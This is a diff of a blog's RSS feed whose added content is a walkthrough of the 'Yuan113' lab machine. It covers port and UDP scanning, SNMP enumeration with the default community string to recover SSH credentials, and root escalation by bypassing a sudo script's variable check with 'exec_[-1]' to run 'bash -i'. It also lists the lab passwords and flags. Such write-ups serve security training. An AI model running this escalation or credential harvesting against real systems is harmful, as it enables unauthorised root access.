@@ -1,37 +1,142 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Bash on Null Blog</title>
     <link>https://nvru.github.io/tags/bash/</link>
     <description>Recent content in Bash on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Thu, 09 Jul 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/bash/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Thu, 09 Jul 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/bash/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Yuan113 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/yuan113/</link>
       <pubDate>Thu, 09 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/yuan113/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.10.10.17&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, obtain initial access by enumerating SNMP credentials, and escalate privileges by exploiting an insecure use of Bash&amp;rsquo;s &lt;code&gt;declare&lt;/code&gt; builtin in a sudo-allowed script.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/yuan113/vm.png&#34; alt=&#34;Machine Information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h2 id=&#34;rustscan&#34;&gt;RustScan&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.17 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.62 (Debian)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and HTTP were exposed, so I began enumerating the web application.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the yuan113 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target IP:</strong> <code>10.10.10.17</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, obtain initial access by enumerating SNMP credentials, and escalate privileges by exploiting an insecure use of Bash&rsquo;s <code>declare</code> builtin in a sudo-allowed script.</p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hmv/yuan113/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h2 id="rustscan">RustScan</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.17 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.62 (Debian)
+</span></span></code></pre></div><p>Only SSH and HTTP were exposed, so I began enumerating the web application.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="http-enumeration">HTTP Enumeration</h2>
+<p>Browsing to the web server revealed nothing more than a simple welcome page containing a quote.</p>
+<p><img alt="Homepage" loading="lazy" src="/images/hmv/yuan113/http.png"></p>
+<p>Viewing the page source also did not reveal any hidden endpoints or interesting comments.</p>
+<hr>
+<h2 id="directory-enumeration">Directory Enumeration</h2>
+<p>Since the website didn&rsquo;t expose any useful functionality, I performed directory brute forcing.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>gobuster dir <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-u http://10.10.10.17 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w /opt/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-x html,php,js,txt,xml,sql,bak,wav,jpg,jpeg,png
+</span></span></code></pre></div><p>The scan completed without discovering any interesting files or directories.</p>
+<p><img alt="Directory Enumeration" loading="lazy" src="/images/hmv/yuan113/dir_brute_nothing.png"></p>
+<p>With HTTP proving to be a dead end, I moved on to enumerate UDP services.</p>
+<hr>
+<h2 id="udp-enumeration">UDP Enumeration</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sU --top-ports <span style="color:#ae81ff">100</span> 10.10.10.17 -oA nmap/top_100_udp
+</span></span></code></pre></div><p>The scan revealed an SNMP service listening on port 161.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT    STATE         SERVICE
+</span></span><span style="display:flex;"><span>68/udp  open|filtered dhcpc
+</span></span><span style="display:flex;"><span>161/udp open          snmp
+</span></span></code></pre></div><p>Using the default community string <code>public</code>, I enumerated the service.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>snmpbulkwalk -c public -v2c 10.10.10.17 | bat -l java
+</span></span></code></pre></div><p>Among the returned data were valid credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>welcome:mMOq2WWONQiiY8TinSRF
+</span></span></code></pre></div><p><img alt="SNMP Credentials" loading="lazy" src="/images/hmv/yuan113/snmp_creds.png"></p>
+<p>Since SSH was the only authentication service exposed on the machine, these credentials were worth trying.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: welcome
+</span></span><span style="display:flex;"><span>Password: mMOq2WWONQiiY8TinSRF
+</span></span></code></pre></div><p>I successfully authenticated via SSH.</p>
+<p><img alt="SSH Login" loading="lazy" src="/images/hmv/yuan113/ssh_as_welcome.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h2 id="welcome--root">welcome → root</h2>
+<p>The first thing I checked was the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>welcome</code> could execute <code>/opt/113.sh</code> as any user, including root, without providing a password.</p>
+<p><img alt="sudo permissions" loading="lazy" src="/images/hmv/yuan113/sudo_l.png"></p>
+<p>My first thought was to modify the script directly, but the file wasn&rsquo;t writable.</p>
+<p><img alt="No Write Permission" loading="lazy" src="/images/hmv/yuan113/no_perm.png"></p>
+<p>Since modifying it wasn&rsquo;t possible, I inspected its source code.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /opt/113.sh
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>sandbox<span style="color:#f92672">=</span><span style="color:#66d9ef">$(</span>mktemp -d<span style="color:#66d9ef">)</span>
+</span></span><span style="display:flex;"><span>cd $sandbox
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[</span> <span style="color:#e6db74">&#34;</span>$#<span style="color:#e6db74">&#34;</span> -ne <span style="color:#ae81ff">3</span> <span style="color:#f92672">]</span>;<span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>        exit
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[</span> <span style="color:#e6db74">&#34;</span>$3<span style="color:#e6db74">&#34;</span> !<span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;mazesec&#34;</span> <span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>        echo <span style="color:#e6db74">&#34;\$3 must be mazesec&#34;</span>
+</span></span><span style="display:flex;"><span>        exit
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">else</span>
+</span></span><span style="display:flex;"><span>        /bin/cp /usr/bin/mazesec $sandbox
+</span></span><span style="display:flex;"><span>        exec_<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$sandbox<span style="color:#e6db74">/mazesec&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[</span> <span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;exec_&#34;</span> <span style="color:#f92672">]</span>;<span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>        exit
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>declare -- <span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$2<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>$exec_
+</span></span></code></pre></div><!-- ![Script Source](/images/hmv/yuan113/mazesec.png) -->
+<p>The script creates a temporary directory using <code>mktemp</code>, changes into it, verifies that exactly three arguments are supplied, and checks that the third argument equals <code>mazesec</code>. If those checks pass, it copies <code>/usr/bin/mazesec</code> into the temporary directory and stores its path in the variable <code>exec_</code>.</p>
+<p>Before executing the binary, the script contains a single protection:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[</span> <span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;exec_&#34;</span> <span style="color:#f92672">]</span>;<span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    exit
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span></code></pre></div><p>Finally, it executes:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>declare -- <span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$2<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>$exec_
+</span></span></code></pre></div><p>Under normal conditions, the script behaves as expected.</p>
+<p><img alt="Normal Execution" loading="lazy" src="/images/hmv/yuan113/normal_test.png"></p>
+<p>The developer attempted to prevent users from overwriting the <code>exec_</code> variable by rejecting the literal string <code>exec_</code>. However, Bash array syntax bypasses this check.</p>
+<p>My first attempt used <code>exec_[</code>, which resulted in an error because the array syntax was incomplete.</p>
+<p><img alt="Failed Attempt" loading="lazy" src="/images/hmv/yuan113/not_close.png"></p>
+<p>Adding an index such as <code>-1</code> or <code>0</code> produces valid Bash syntax while still modifying the original variable.</p>
+<p><img alt="Successful Bypass" loading="lazy" src="/images/hmv/yuan113/close_exec.png"></p>
+<p>To verify code execution, I first replaced the command with <code>id</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /opt/113.sh <span style="color:#e6db74">&#39;exec_[-1]&#39;</span> id mazesec
+</span></span></code></pre></div><p>The output confirmed that the command was executed with root privileges.</p>
+<p><img alt="Root id" loading="lazy" src="/images/hmv/yuan113/id_work_asroot.png"></p>
+<p>Replacing <code>id</code> with an interactive shell resulted in a root shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /opt/113.sh <span style="color:#e6db74">&#39;exec_[-1]&#39;</span> <span style="color:#e6db74">&#39;bash -i&#39;</span> mazesec
+</span></span></code></pre></div><p><img alt="Root Shell" loading="lazy" src="/images/hmv/yuan113/root.png"></p>
+<p>After gaining root access, I recovered the root password from <code>/root</code>.</p>
+<p><img alt="Root Password" loading="lazy" src="/images/hmv/yuan113/root_passwd.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>welcome:mMOq2WWONQiiY8TinSRF
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:9R3dosCkcEA3OQIzCoYO
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:flag{user-21539141ad1bc8ab9d26420aecb2415b}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:flag{root-9f283fe2f6363f99f80ed7f3f3c3cb19}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
